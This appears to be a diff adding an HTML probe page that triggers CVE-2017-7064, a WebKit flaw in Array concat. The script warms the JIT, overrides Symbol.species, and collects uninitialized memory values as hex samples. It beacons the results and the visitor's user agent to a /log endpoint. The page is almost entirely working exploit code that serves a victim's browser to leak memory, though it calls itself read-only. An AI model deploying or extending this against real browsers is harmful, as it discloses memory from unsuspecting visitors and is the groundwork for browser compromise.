@@ -1,0 +1,51 @@
+<!doctype html>
+<html><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width">
+<title>uninit probe</title>
+<style>body{background:#000;color:#eee;font:15px -apple-system,Helvetica;margin:12px}pre{white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<pre id="out">start</pre>
+<script>
+var out = document.getElementById('out');
+function log(s){ out.textContent += '\n' + s; try{ (new Image()).src='/log?d='+encodeURIComponent(s); }catch(e){} }
+
+// CVE-2017-7064: JSArray::appendMemcpy copies an undecided (uninitialized)
+// source butterfly into a typed destination.  Read-only probe: no writes, no
+// native code, just see whether uninitialized values surface.
+function optNewArrayAndConcat() {
+    var a = [,,,,,,,,,];
+    return Array.prototype.concat.apply(a);
+}
+
+function run(tag) {
+    var nz = 0, sample = [], tries = 0;
+    Array.prototype.constructor = { [Symbol.species]: function () { return [{}]; } };
+    // warm up the fast path / JIT
+    for (var i = 0; i < 20000; i++) { try { optNewArrayAndConcat().fill({}); } catch (e) {} }
+    for (var j = 0; j < 20000; j++) {
+        tries++;
+        var res;
+        try { res = optNewArrayAndConcat(); } catch (e) { log(tag+' throw '+e); break; }
+        if (res[0]) {
+            nz++;
+            if (sample.length < 4) {
+                var v = res[0];
+                var d = (typeof v === 'number') ? v : -1;
+                var dv = new DataView(new ArrayBuffer(8));
+                dv.setFloat64(0, d);
+                var hex = '';
+                for (var b = 0; b < 8; b++) hex += ('0' + dv.getUint8(b).toString(16)).slice(-2);
+                sample.push(typeof v + ':' + hex);
+            }
+        }
+    }
+    log(tag + ' tries=' + tries + ' nonzero=' + nz + ' sample=' + sample.join(','));
+}
+
+window.onerror = function (m, u, l) { log('ONERROR ' + m + ' @' + l); return true; };
+log('ua ' + navigator.userAgent.replace(/^Mozilla\/5\.0 /, '').slice(0, 60));
+run('probe1');
+run('probe2');
+log('done');
+</script>
+</body></html>
